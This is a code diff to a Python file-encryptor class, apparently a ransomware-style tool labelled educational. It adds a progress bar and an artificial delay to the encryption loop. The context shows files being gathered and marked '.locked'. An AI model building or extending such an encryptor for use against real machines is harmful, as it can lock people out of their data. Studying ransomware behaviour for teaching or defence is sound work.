@@ -7,6 +7,8 @@ For educational purposes only.
 
 import os
 import base64
+import time
+import sys
 from pathlib import Path
 from typing import List, Tuple
 from cryptography.fernet import Fernet
@@ -61,6 +63,30 @@ class FileEncryptor:
         target_files = [f for f in target_files if not f.suffix == '.locked']
         
         return sorted(target_files)
+    
+    def _print_progress_bar(self, current: int, total: int, file_name: str = "", bar_length: int = 40):
+        """
+        Print a progress bar for encryption progress.
+        
+        Args:
+            current: Current file number
+            total: Total number of files
+            file_name: Name of current file being processed
+            bar_length: Length of the progress bar
+        """
+        percent = current / total
+        filled_length = int(bar_length * percent)
+        bar = '█' * filled_length + '░' * (bar_length - filled_length)
+        
+        # Truncate filename if too long
+        display_name = file_name[:30] + '...' if len(file_name) > 33 else file_name
+        
+        sys.stdout.write(f'\r[{bar}] {current}/{total} ({percent*100:.1f}%) | {display_name}')
+        sys.stdout.flush()
+        
+        if current == total:
+            sys.stdout.write('\n')
+            sys.stdout.flush()
     
     def encrypt_file(self, file_path: Path) -> Tuple[bool, str]:
         """
@@ -184,15 +210,21 @@ class FileEncryptor:
                 results['messages'].append(f"Would encrypt: {file_path.name}")
             return results
         
+        print(f"[*] Starting encryption with progress visualization...\n")
+        
         # Actual encryption
         for idx, file_path in enumerate(target_files, 1):
+            # Show progress bar
+            self._print_progress_bar(idx, len(target_files), file_path.name)
             # Track statistics before encryption
             if stats:
                 stats.add_file(file_path, success=True)
             
+            # Add small delay to simulate encryption time (more realistic)
+            time.sleep(0.1)
+            
             success, message = self.encrypt_file(file_path)
             results['messages'].append(message)
-            print(f"    {message}")
             
             if success:
                 results['successful'] += 1
